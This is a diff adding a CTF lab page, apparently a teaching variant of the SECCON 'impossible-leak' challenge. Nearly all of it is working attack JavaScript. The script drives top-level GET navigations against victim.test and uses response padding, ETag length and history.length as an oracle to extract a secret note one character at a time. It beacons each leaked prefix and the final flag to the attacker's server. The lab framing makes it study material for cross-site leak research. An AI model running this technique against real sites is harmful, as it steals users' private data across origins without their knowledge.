@@ -1,0 +1,265 @@
+<body>
+  <style>
+    * { box-sizing: border-box; }
+    body { margin: 0; font: 14px/1.5 system-ui, -apple-system, sans-serif; color: #1f2328; background: #f6f7f9; }
+    .visually-hidden { position: absolute !important; left: -9999px !important; width: 1px; height: 1px; overflow: hidden; }
+    #intro { max-width: 640px; margin: 32px; padding: 20px 24px; background: #fff; border: 1px solid #e5e7eb; border-radius: 12px; }
+    #intro h1 { font-size: 18px; margin: 0 0 8px; }
+    #intro p { margin: 0 0 8px; }
+    #intro ol { margin: 8px 0 0; padding-left: 20px; }
+    #intro li { margin: 3px 0; }
+    #intro code { background: #eef1f4; padding: 1px 6px; border-radius: 4px; font-size: 13px; }
+    #panel { position: fixed; right: 16px; top: 16px; bottom: 16px; width: 440px; max-width: calc(100vw - 32px);
+      display: flex; flex-direction: column; background: #0b0e14; color: #c9d1d9;
+      font: 13px/1.5 ui-monospace, SFMono-Regular, Menlo, monospace;
+      border-radius: 12px; box-shadow: 0 10px 40px rgba(0,0,0,.28); overflow: hidden; z-index: 9999; }
+    #panel .head { display: flex; align-items: center; gap: 10px; padding: 12px 14px; border-bottom: 1px solid #1f2937; }
+    #panel button { font: inherit; font-weight: 600; cursor: pointer; background: #2f81f7; color: #fff; border: 0; border-radius: 8px; padding: 8px 14px; }
+    #panel button:disabled { opacity: .45; cursor: not-allowed; }
+    #panel .status { margin-left: auto; color: #8b949e; }
+    #panel .status b { color: #3fb950; }
+    #panel .meta { display: grid; grid-template-columns: auto 1fr; gap: 4px 12px; padding: 10px 14px; border-bottom: 1px solid #1f2937; }
+    #panel .meta .k { color: #8b949e; }
+    #panel .meta b { color: #58a6ff; word-break: break-all; }
+    #panel .logwrap { flex: 1; overflow: auto; }
+    #panel table { width: 100%; border-collapse: collapse; }
+    #panel th { position: sticky; top: 0; background: #0b0e14; color: #8b949e; text-align: left; font-weight: 500; padding: 6px 14px; border-bottom: 1px solid #1f2937; }
+    #panel td { padding: 3px 14px; vertical-align: top; border-bottom: 1px solid #12161f; }
+    #panel td.p { word-break: break-all; }
+    #panel tr.hit td { color: #e3b341; font-weight: 700; }
+    #panel tr.miss td { color: #6e7681; }
+    #panel tr.msg td { color: #f85149; white-space: normal; }
+    #panel .hint { padding: 10px 14px; border-top: 1px solid #1f2937; color: #6e7681; }
+  </style>
+  <main id="intro">
+    <h1>Lab06 — Variant B: GET top-level navigation (stealth)</h1>
+    <p><b>Same ETag-length leak, different amplification.</b> Variant A plants padding notes via cross-site <code>POST /new</code> (visible notes, only works inside the ~2-min Lax-POST window). Variant B pads the <b>response</b> with a reflected GET param (<code>rpad</code>) and drives the whole attack through <b>top-level GET navigation</b>: no notes are planted (stealthy) and the Lax cookie rides <b>every</b> navigation, so there is <b>no 2-minute limit</b>.</p>
+    <ol>
+      <li>Open <code>http://victim.test</code> and create a known note (e.g. <code>FLAG{abc}</code>) - same session.</li>
+      <li>Return to this page <b>with <code>?known=FLAG{</code></b>, then click <b>Start attack</b>.</li>
+      <li>Watch the panel leak character by character; <code>known</code> must rebuild the note you created.</li>
+    </ol>
+    <p><b>What differs from variant A:</b></p>
+    <ol>
+      <li><b>No writes</b>: variant B never calls <code>POST /new</code>. Check the victim - your note list stays exactly as you left it.</li>
+      <li><b>No 2-min window</b>: cross-site top-level GET keeps sending the Lax cookie, so the leak can run indefinitely (no incognito churn needed).</li>
+      <li>The <code>known+X</code> row (e.g. <code>abcX</code>) is <b>threshold calibration</b>, NOT a found character (<code>X</code> not in flag). Real characters are the <code>known+[a-z_]</code> rows.</li>
+      <li>For a full one-shot leak, submit this page to the <b>bot</b> (Report) - same as variant A.</li>
+    </ol>
+  </main>
+  <!-- Panel quan sát self-test (luôn hiện). Bot headless không nhìn DOM nên vô hại. -->
+  <div id="panel">
+    <div class="head">
+      <button id="start">Start attack</button>
+      <span class="status">status: <b id="status">idle</b></span>
+    </div>
+    <div class="meta">
+      <span class="k">known</span><b id="known">—</b>
+      <span class="k">threshold</span><b id="threshold">—</b>
+    </div>
+    <div class="logwrap">
+      <table>
+        <thead><tr><th>prefix</th><th>diff</th><th>verdict</th></tr></thead>
+        <tbody id="log"></tbody>
+      </table>
+    </div>
+    <p class="hint">Create a note via the victim UI (same session), then Start. The bot runs automatically, no Start needed.</p>
+  </div>
+  <script type="module">
+    // Variant B (teaching extension, NOT in upstream): the ETag-length leak of
+    // SECCON "impossible-leak" driven entirely by top-level GET navigation.
+    // Response padding comes from the reflected `rpad` GET param, not planted
+    // notes, so nothing is written to the victim and the Lax-POST 2-min window
+    // never applies. Oracle (got431/getThreshold/run) is the same as variant A.
+    const BASE_URL = "http://victim.test";
+    const CHARS = [..."_abcdefghijklmnopqrstuvwxyz"];
+
+    const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+    // Pacing between oracle navigations. Variant B sends no CSRF POST, so the
+    // Lax-POST 2-minute window never applies; STEP only spaces out navigations.
+    const STEP = 100;
+
+    // ---- panel quan sát (chỉ hữu ích trong GUI; bot bỏ qua) ----
+    const panelBody = document.getElementById("log");
+    const setStatus = (s) => (document.getElementById("status").textContent = s);
+    const setField = (id, v) => (document.getElementById(id).textContent = v);
+    const addRow = (prefix, diff, verdict, cls) => {
+      const tr = document.createElement("tr");
+      if (cls) tr.className = cls;
+      const cells = [[prefix, "p"], [diff, ""], [verdict, ""]];
+      for (const [text, c] of cells) {
+        const td = document.createElement("td");
+        if (c) td.className = c;
+        td.textContent = text;
+        tr.appendChild(td);
+      }
+      panelBody.appendChild(tr);
+      tr.scrollIntoView({ block: "nearest" });
+    };
+    const panelLog = (o) => {
+      if (o && "diff" in o) {
+        const hit = o.diff === 2;
+        addRow(o.prefix ?? "", "diff=" + o.diff, hit ? "HIT (431)" : "miss (200)", hit ? "hit" : "miss");
+        // prefix HIT không kết thúc bằng "X" (baseline known+"X") = flag dựng dần
+        if (hit && !String(o.prefix).endsWith("X")) setField("known", o.prefix);
+      } else if (o && "threshold" in o) {
+        setField("threshold", "len=" + o.length + " → " + o.threshold);
+      }
+    };
+    // debug KÉP: beacon (log server + đường bot) + panel (quan sát GUI).
+    const debug = (o) => { navigator.sendBeacon("/debug", JSON.stringify(o)); panelLog(o); };
+
+    // Tiền tố đã biết đến TỪ URL param ?known= (không hardcode trong code).
+    let known = new URLSearchParams(location.search).get("known");
+
+    // Cửa sổ mở lazy: bot auto-run (popup tự do); GUI cần Start (gesture) vì popup bị chặn.
+    let win = null;
+    const openWindows = () => {
+      win = open("about:blank");
+      return !!win;
+    };
+
+    // Variant B pads the RESPONSE via the reflected `rpad` GET param instead of
+    // planting notes. `rpad` fills the search page to 0xfff so that when the
+    // secret note matches the query, its extra <li> tips the body over 0x1000 —
+    // making the weak ETag one hex digit longer (the leak bit). No POST is sent,
+    // so no notes are written and there is no Lax-POST 2-minute window.
+    const RESP_BASE = 3603;               // measured: search page w/ rpad present, 0 matching notes, minus rpad length
+    const RPAD_FILL = 0x1000 - RESP_BASE - 1;   // baseline body = 0xfff (4095); a matching <li> crosses to 0x1000
+    // Plain "a" so escaped length == raw length; a char like < or & would inflate
+    // the HTML-escaped body and shift the 0xfff baseline.
+    const RPAD = "a".repeat(RPAD_FILL);
+
+    const getUrl = (prefix, padLength, nonce) =>
+      `${BASE_URL}/?${new URLSearchParams({
+        query: prefix,
+        rpad: RPAD,
+        pad: nonce.padEnd(padLength, "x"),
+      })}`;
+
+    const got431 = async (prefix, padLength) => {
+      const nonce = (Math.random() + "").padEnd(20, "0");
+      const url = getUrl(prefix, padLength, nonce);
+
+      const len1 = win.history.length;
+
+      win.location = url;
+      await sleep(STEP);
+      win.location = url;
+      await sleep(STEP);
+      win.location = "about:blank";
+      await sleep(STEP);
+      const len2 = win.history.length;
+
+      const diff = len2 - len1;
+      // If a 431 error occurs: diff === 2
+      // Otherwise: diff === 3
+
+      if (len2 > 45) {
+        // In Chromium, the maximum number of `history.length` is 50.
+        // ref. https://source.chromium.org/chromium/chromium/src/+/df9f2fd80f9b8697c877c2c7e7f19d9f389291b8:third_party/blink/public/common/history/session_history_constants.h;l=11
+        win.close();
+        win = open("about:blank");
+        await sleep(STEP);
+      }
+
+      debug({ prefix, len1, len2, diff });
+      return diff === 2;
+    };
+
+    let left = 10000;
+    let right = 18000;
+    const getThreshold = async () => {
+      // GUI (nhiễu): re-calibrate TOÀN DẢI mỗi vị trí, tránh ngưỡng trôi tích luỹ qua
+      // từng ký tự (right không reset + left trôi -> vị trí sâu miss ký tự thật).
+      // Bot (sạch, headless): giữ tối ưu gốc (nudge) cho nhanh + đúng budget 60s.
+      if (!navigator.webdriver) { left = 10000; right = 18000; }
+      left -= 50;
+      while (right - left > 1) {
+        const mid = (right + left) >> 1;
+        if (await got431(known + "X", mid)) {
+          right = mid;
+        } else {
+          left = mid;
+        }
+      }
+
+      return left;
+    };
+
+    // Vòng lặp chính (bọc trong run() để bot auto-run và GUI Start dùng chung entry).
+    async function run() {
+      while (true) {
+        const threshold = await getThreshold();
+        debug({ length: known.length, threshold });
+        let exists = false;
+        for (const c of CHARS) {
+          if (!(await got431(known + c, threshold))) continue;   // miss nhanh
+          // Xác nhận lại: 431 giả (nhiễu) hiếm khi lặp; hit thật thì có. Cần >=2/3.
+          let hits = 1;
+          for (let i = 0; i < 2; i++) if (await got431(known + c, threshold)) hits++;
+          if (hits < 2) continue;                                // 1/3 -> false positive, bỏ
+          known += c;
+          exists = true;
+          navigator.sendBeacon("/leak", known);
+          break;
+        }
+        if (!exists) {
+          // Stop: no [a-z_] char matched. Variant B has no 2-min window (no POST);
+          // a truncated flag means the secret note is not in this session.
+          addRow("", "", "Stopped at known=" + known + ". If truncated: ensure the flag note exists in this same session, then rerun with ?known=" + known, "msg");
+          break;
+        }
+      }
+
+      const flag = known + "}";
+      navigator.sendBeacon("/flag", flag);
+    }
+
+    // Entry chung cho bot (auto) và GUI (Start). `running` chặn chạy chồng.
+    let running = false;
+    const main = async () => {
+      if (running) return;
+      if (!known) {
+        addRow("", "", "missing prefix - add ?known=FLAG{ to the URL then Enter (reload the page)", "msg");
+        setStatus("error");
+        return;
+      }
+      running = true;
+      const btn = document.getElementById("start");
+      btn.disabled = true;
+      setStatus("running");
+      try {
+        await run();
+        setStatus("done");
+      } catch (e) {
+        addRow("", "", String((e && e.message) || e), "msg");
+        setStatus("error");
+      } finally {
+        running = false;
+        btn.disabled = false;
+      }
+    };
+
+    // Chỉ BOT auto-run (navigator.webdriver=true). GUI người dùng KHÔNG tự chạy —
+    // chờ bấm Start (tránh popup tự kích hoạt ngay khi load trang).
+    if (navigator.webdriver && openWindows()) main();
+
+    // Đường GUI: popup bị chặn lúc load -> chờ Start (user-gesture). Start = chạy lại sạch.
+    document.getElementById("start").addEventListener("click", () => {
+      if (running) return;
+      // Reset sạch để CHẠY LẠI được sau lỗi: đóng cửa sổ hỏng rồi mở mới.
+      try { if (win) win.close(); } catch (e) {}
+      win = null;
+      if (!openWindows()) {
+        addRow("", "", "popup blocked - allow popups for attacker.test then click again", "msg");
+        return;
+      }
+      known = new URLSearchParams(location.search).get("known");
+      left = 10000;
+      right = 18000;
+      panelBody.innerHTML = "";
+      main();
+    });
+  </script>
+</body>
